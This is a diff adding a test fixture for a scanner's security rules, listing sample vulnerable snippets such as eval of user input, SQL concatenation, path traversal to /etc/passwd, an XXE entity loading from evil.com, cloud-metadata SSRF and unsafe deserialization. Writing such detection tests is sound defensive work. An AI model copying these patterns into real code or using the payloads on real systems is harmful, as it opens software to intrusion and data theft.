@@ -1,0 +1,98 @@
+# Rule Type: Security Vulnerabilities
+# Tests for rules: vuln_eval_user_input, vuln_sql_concatenation, vuln_path_traversal,
+#   vuln_xxe, vuln_command_injection, vuln_ssrf, vuln_open_redirect,
+#   vuln_weak_crypto, vuln_insecure_random, vuln_debug_mode,
+#   vuln_tls_verify_disabled, vuln_cors_wildcard, vuln_deserialization,
+#   vuln_ssrf_dynamic_url, vuln_sql_interpolation, vuln_xss_sink,
+#   vuln_template_injection, vuln_ldap_injection, vuln_header_injection,
+#   vuln_zip_slip, vuln_prototype_pollution, vuln_unsafe_upload, vuln_redos
+
+--- vuln_eval_user_input ---
+eval(request.query)
+eval(user_input)
+
+--- vuln_sql_concatenation ---
+query = "SELECT * FROM users WHERE id = " + userId
+sql = "DELETE FROM sessions WHERE token='" + token + "'"
+
+--- vuln_path_traversal ---
+../../../etc/passwd
+..%2f..%2f..%2fetc/shadow
+
+--- vuln_xxe ---
+<!ENTITY xxe SYSTEM "file:///etc/passwd">
+<!ENTITY xxe SYSTEM "http://evil.com/malicious.dtd">
+
+--- vuln_command_injection ---
+os.system("ping " + request.args)
+subprocess.call("curl " + user_input, shell=True)
+
+--- vuln_ssrf ---
+fetch("http://127.0.0.1:8080/admin")
+requests.get("http://metadata.google.internal/computeMetadata/v1/")
+
+--- vuln_open_redirect ---
+redirect = "https://evil.com/phishing"
+location = "http://attacker.example.com"
+
+--- vuln_weak_crypto ---
+hashlib.md5(data).hexdigest()
+MD5(password)
+
+--- vuln_insecure_random ---
+token = Math.random()
+session_id = random.random()
+
+--- vuln_debug_mode ---
+debug = true
+development: enabled
+
+--- vuln_tls_verify_disabled ---
+verify = False
+InsecureSkipVerify: true
+curl -k https://example.com
+
+--- vuln_cors_wildcard ---
+Access-Control-Allow-Origin: *
+allow_origins = ["*"]
+
+--- vuln_deserialization ---
+pickle.loads(user_data)
+yaml.load(request.body)
+unserialize($_GET['data'])
+
+--- vuln_ssrf_dynamic_url ---
+fetch(request.url)
+requests.get(params.target)
+
+--- vuln_sql_interpolation ---
+f"SELECT * FROM users WHERE id = {user_id}"
+"SELECT * FROM accounts WHERE name = '%s'" % username
+
+--- vuln_xss_sink ---
+element.innerHTML = request.query
+document.write(user_input)
+
+--- vuln_template_injection ---
+render_template_string(request.args)
+Template(user_input).render()
+
+--- vuln_ldap_injection ---
+ldap.filter = "(cn=" + request.user + ")"
+
+--- vuln_header_injection ---
+res.setHeader("Location", request.query)
+
+--- vuln_zip_slip ---
+zip.extract(entry.name, destination)
+
+--- vuln_prototype_pollution ---
+obj.__proto__.polluted = true
+Object.assign({}, JSON.parse(userInput))
+
+--- vuln_unsafe_upload ---
+file.save(filename=request.filename)
+
+--- vuln_redos ---
+/(a+)+$/
+/(\w+)+$/
